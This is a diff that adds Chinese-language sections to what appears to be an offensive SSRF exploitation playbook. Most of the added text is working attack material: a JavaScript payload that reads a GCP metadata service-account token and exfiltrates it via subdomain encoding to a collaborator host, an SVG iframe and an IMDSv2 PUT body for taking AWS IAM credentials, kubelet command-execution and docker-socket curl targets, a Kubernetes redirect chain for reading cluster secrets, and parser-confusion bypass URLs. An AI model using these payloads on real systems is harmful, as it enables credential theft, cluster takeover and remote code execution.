@@ -152,6 +152,83 @@ curl -s -G '<TARGET>/api/fetch' --data-urlencode 'apiUrl=http://a2.<COLLAB>/' -o
 
 判据：`oob.log` 里该子域出现 A 查询或 HTTP 请求、`remote-address` 是云厂商段/目标出口 IP = `ssrf-blind`；只有 DNS 无 HTTP = 停在解析层，按 `ssrf-unverified`。
 
+### 补充：hunt-ssrf 的可执行细节
+
+**反例先记住（这类「看起来像 SSRF」的判定最贵）**：SharePoint `/_layouts/15/download.aspx?SourceUrl=` 回 500 且标题里带 `The Web application at <我的URL> could not be found`——看着像服务端处理了 URL，实测 **38 条带 Collaborator 标记的 payload、12+ 个吃 URL 的参数，零 DNS/HTTP 回调**。那句是错误字符串格式化（SP 内部 `SPFile/SPWebApplication` 解析器），不是取数器。结论：**没有任何回调就不写 SSRF**。
+
+**先判「盲」还是「全回读」，一条请求定生死**：
+
+```bash
+curl -s -G '<TARGET>/api/fetch' --data-urlencode 'url=https://example.com/' -H 'Content-Type: application/json'
+# 响应里出现 {"statusCode":200,"data":"<!doctype html>…<title>Example Domain</title>…"} ⇒ full-read
+# 只有状态码/耗时差异 ⇒ blind，按本卡 §3.6 走 OOB，且不得升格成「可读 metadata」
+```
+
+**参数发现（人工列不全时用 ffuf 扫参数名）**
+
+```bash
+ffuf -w /usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt \
+  -u "https://<TARGET>/api/endpoint?FUZZ=https://<COLLAB>/" -fs 0 -mc all
+```
+
+**源码/白盒 sink 三连 grep**（有源码或 sourcemap 时最快的路径）
+
+```bash
+grep -rE "(fetch|curl|urllib|requests\.get|http\.get|axios\.get)\s*\(" --include="*.py" --include="*.js" --include="*.go"
+grep -rE "(url|uri|endpoint|redirect|src|source)\s*=\s*req\.(query|body|params)" --include="*.js"
+grep -rE "(follow_redirects|allow_redirects|followRedirects)\s*=\s*[Tt]rue"      # 只校验首跳的经典成因
+```
+
+**无头浏览器/渲染型入口（PDF、截图、预览）的外带**：响应体被吞时用子域编码把数据带出来——
+
+```javascript
+fetch('http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token',
+      {headers:{'Metadata-Flavor':'Google'}}).then(r=>r.text())
+  .then(d=>{ new Image().src='https://'+btoa(d).slice(0,50)+'.<COLLAB>/'; });
+```
+
+**K8s 聚合层的 302 链（把 SSRF 变成集群级读权限）**：能注册 API 扩展服务时返回 `302 Location: http://127.0.0.1:6443/api/v1/secrets`，聚合代理若自动跟随跳转又不重新校验目标，就会以**集群凭据**去取 secret 并把结果回给我们——低权限注册能力直接升到全集群读。
+
+**Attribution 纪律**：每个候选参数用**全新子域**单独发一发、中间拉一次结果；四个字段一发批量打出去，回调到了也说不清是哪个 sink（必须重测）。每轮都塞一条已知可用原语做基线，否则「零命中」无法区分「没有 SSRF」与「监听器坏了」。
+
+### 补充：offensive-ssrf 的可执行细节
+
+**渲染型入口（PDF / 截图 / 图表）用 SVG 承载 iframe**——比直接给 URL 更容易绕过取数器的 scheme 校验：
+
+```xml
+<svg xmlns:xlink="http://www.w3.org/1999/xlink" width="800" height="500">
+  <foreignObject width="800" height="500"><body xmlns="http://www.w3.org/1999/xhtml">
+    <iframe src="http://169.254.169.254/latest/meta-data/" width="800" height="500"></iframe>
+  </body></foreignObject>
+</svg>
+```
+
+**IMDSv2 走 SSRF 的两种可行入口**（纯 GET 打不动，回 405）：① 入口本身支持 PUT（webhook、API 网关）；② body 里可控 `method`/`headers` 字段——`{"url":"http://169.254.169.254/latest/api/token","method":"PUT","headers":{"X-aws-ec2-metadata-token-ttl-seconds":"21600"}}`，拿到 token 再打 `iam/security-credentials/<ROLE>`。
+
+**内网面清单（拿到回显型 SSRF 后按这张表铺）**
+
+```bash
+# K8s：kubelet 直接执行
+curl 'http://127.0.0.1:10250/pods'; curl -X POST 'http://127.0.0.1:10250/run/<ns>/<pod>/<ctr>' -d 'cmd=id'
+curl 'http://127.0.0.1:10255/pods'                    # legacy 只读端口，常还开着
+# 服务网格控制面
+curl 'http://127.0.0.1:15000/config_dump' '…:15000/clusters' '…:15000/certs'   # Envoy admin：全 mesh 配置与证书
+curl 'http://127.0.0.1:8080/debug/endpointz'          # Pilot 服务发现
+curl 'http://127.0.0.1:4191/metrics'                  # Linkerd：拓扑泄露
+curl 'http://127.0.0.1:8500/v1/agent/self' '…/v1/catalog/services'            # Consul
+# 集群内服务发现（DNS 名直接可达）
+curl 'http://grafana.monitoring.svc.cluster.local:3000' 'http://prometheus.monitoring.svc.cluster.local:9090/api/v1/query?query=up'
+curl 'http://argocd-server.argocd.svc.cluster.local' 'http://kubernetes-dashboard.kube-system.svc.cluster.local'
+# 容器运行时 socket（入口支持 unix:// 时）
+curl 'http://<TARGET>/?url=unix:///var/run/docker.sock:/v1.40/containers/json'
+```
+
+**解析器差异的少见变体（前面的编码表用完再上这些）**：`http://127.1.1.1:80\@127.2.2.2:80/`、`http://127.1.1.1:80:\@@127.2.2.2:80/`、`0://evil.com:80;http://google.com:80/`、Unicode 圈字 `http://ⓔⓧⓐⓜⓟⓛⓔ.ⓒⓞⓜ`、zone-scoped IPv6 `http://[fe80::1%25lo0]:80`、纯编码 `http://%32%31%36%2e%35%38%2e%32%31%34%2e%32%32%37`、`http://0xNaN.0xNa0x0NaN` 这类 NaN 变体（部分解析器会当 0.0.0.0）。
+
+**HTTP/2 连接复用（coalescing）绕过 host 白名单**：同一证书 SAN 覆盖的两个域名会复用同一条 TLS 连接——白名单校验过的主机名与实际 `:authority` 不一致时，过滤器看到的和真正访问的可能不是同一台。防护侧要求 SNI 与 `Host` 每次一致，正是因为这个。
+
+**时间型判定**：`http://slowwly.robertomurray.co.uk/delay/5000/url/http://www.google.com` 让入口明显变慢，用来确认「服务端真的在等这个 URL」。
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
